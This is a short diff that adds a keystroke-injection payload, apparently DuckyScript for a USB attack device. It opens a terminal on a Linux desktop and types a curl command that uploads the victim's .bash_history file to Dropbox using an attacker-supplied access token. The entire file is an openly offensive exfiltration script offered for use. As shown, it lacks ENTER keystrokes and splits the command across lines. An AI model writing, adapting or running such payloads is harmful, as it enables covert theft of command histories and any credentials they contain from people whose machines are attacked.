@@ -1,0 +1,8 @@
+DEFINE #API_TOKEN [DROPBOX_ACCESS_TOKEN]
+ALT-F2
+STRING xfce4-terminal
+STRING curl -X POST https://content.dropboxapi.com/2/files/upload
+STRING --header "Authorization: Bearer
+STRING #API_TOKEN
+STRING " --header "Dropbox-API-Arg: {\"path\": \"/home/$USER/.bash_history\"}"
+STRING --header "Content-Type: application/octet-stream" --data-binary @.bash_history
